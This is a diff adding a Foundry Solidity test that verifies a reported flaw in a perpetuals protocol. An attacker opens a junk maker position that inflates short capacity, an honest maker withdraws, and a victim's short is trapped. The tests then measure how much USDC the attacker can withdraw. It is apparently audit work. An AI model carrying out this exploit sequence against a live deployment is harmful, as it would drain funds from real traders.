@@ -1,0 +1,140 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../Base.sol";
+import {Perp} from "../../src/Perp.sol";
+import {PoolId} from "@uniswap/v4-core/src/types/PoolId.sol";
+import {IBeacon} from "@strobe/beacons/src/interfaces/IBeacon.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+/// Verification pass on the "junk short capacity" claim: quantify what the ceiling actually admits.
+contract JunkCapVerify is Base {
+    Perp perp;
+    IBeacon beacon;
+    PoolId poolId;
+
+    address attacker = makeAddr("attacker");
+    address victim = makeAddr("victim");
+
+    function setUp() public override {
+        super.setUp();
+        (beacon, perp, poolId) = deployBeaconAndPerp();
+    }
+
+    function _junk() internal returns (uint256) {
+        return openMaker(perp, attacker, attacker, 5e6, 3_320_000_000_000, MIN_TICK, MIN_TICK + 30);
+    }
+
+    function tryShort(uint256 size) external {
+        require(msg.sender == address(this));
+        uint256 s = vm.snapshotState();
+        openTaker(perp, victim, victim, 1_000_000e6, -int256(size));
+        vm.revertToState(s);
+    }
+
+    /// Largest short actually openable with a big honest book present, junk capacity registered.
+    function test_maxOpenableShort_fixed() public {
+        openMaker(perp); // 200 USDC, ticks ~40-60, L=1e8
+        _junk();
+        uint256 lo;
+        uint256 hi = 10e6; // 10 perps
+        while (lo < hi) {
+            uint256 mid = lo + (hi - lo + 1) / 2;
+            (bool ok,) = address(this).call(abi.encodeWithSelector(this.tryShort.selector, mid));
+            if (ok) lo = mid;
+            else hi = mid - 1;
+        }
+        emit log_named_uint("max openable short in ONE tx (perp units, 1e6=1 perp)", lo);
+        emit log_named_uint("registered cap.short", perp.capacity().short);
+        emit log_named_uint("honest-only cap.short would be", 1_685_576);
+    }
+
+    /// Can OI be walked up past the honest book over many blocks (EMA drifting)?
+    function test_walkShortOiUp() public {
+        openMaker(perp);
+        _junk();
+        deal(USDC, victim, 100_000_000e6);
+        uint256 total;
+        uint256 opened;
+        for (uint256 i; i < 40; ++i) {
+            vm.warp(block.timestamp + 30 minutes);
+            uint256 step = 0.2e6;
+            (bool ok,) = address(this).call(abi.encodeWithSelector(this.tryShortKeep.selector, step));
+            if (ok) {
+                total += step;
+                opened++;
+            }
+        }
+        emit log_named_uint("short OI walked up over 40 half-hour steps (perp units)", total);
+        emit log_named_uint("successful opens", opened);
+        emit log_named_uint("oi.short", perp.openInterest().short);
+        emit log_named_uint("cap.short", perp.capacity().short);
+
+    }
+
+    function tryShortKeep(uint256 size) external {
+        require(msg.sender == address(this));
+        openTaker(perp, address(uint160(uint256(keccak256(abi.encode(size, block.timestamp))))), victim, 100_000e6, -int256(size));
+    }
+
+    /// Does the trapped short keep paying rent to the junk maker, and does the attacker get real USDC
+    /// that the trapped taker has NOT yet paid in?
+    function test_strandedRentIsUnbacked() public {
+        uint256 honest = openMaker(perp);
+        uint256 shortPos = openTaker(perp, victim, victim, 100e6, -0.4e6);
+        uint256 junk = _junk();
+
+        // honest maker walks out (only possible because of the junk capacity)
+        vm.prank(MAKER_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: honest,
+                marginDelta: 0,
+                liquidityDelta: -int128(LIQUIDITY - 1),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+
+        // taker is stuck
+        vm.startPrank(victim);
+        vm.expectRevert(InsufficientLiquidityToFill.selector);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: shortPos, marginDelta: 0, perpDelta: 0.4e6, amt1Limit: type(uint256).max})
+        );
+        vm.stopPrank();
+
+        // liquidation of the stranded taker
+        vm.warp(block.timestamp + 365 days);
+        perp.touch();
+        (bool liqOk, bytes memory ret) = address(perp).call(
+            abi.encodeCall(perp.liquidateTaker, (shortPos, makeAddr("liq"), 0.4e6))
+        );
+        emit log_named_string("liquidate stranded taker after 1y ok?", liqOk ? "YES" : "no");
+        if (!liqOk) emit log_named_bytes32("selector", bytes32(ret));
+
+        // attacker harvests
+        vm.prank(attacker);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: junk, marginDelta: 0, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        uint128 m = position(perp, junk).margin;
+        emit log_named_uint("junk margin after 1y", m);
+        emit log_named_uint("taker margin (unsettled, on-book)", position(perp, shortPos).margin);
+
+        uint256 bal = usdc.balanceOf(attacker);
+        vm.prank(attacker);
+        (bool wOk, bytes memory wret) = address(perp).call(
+            abi.encodeCall(
+                perp.adjustMaker,
+                (AdjustMakerParams({posId: junk, marginDelta: -int128(m - 5e6), liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0}))
+            )
+        );
+        emit log_named_string("withdraw ok?", wOk ? "YES" : "no");
+        if (!wOk) emit log_named_bytes32("selector", bytes32(wret));
+        emit log_named_uint("USDC pulled by attacker", usdc.balanceOf(attacker) - bal);
+        emit log_named_uint("USDC left in perp", usdc.balanceOf(address(perp)));
+    }
+}
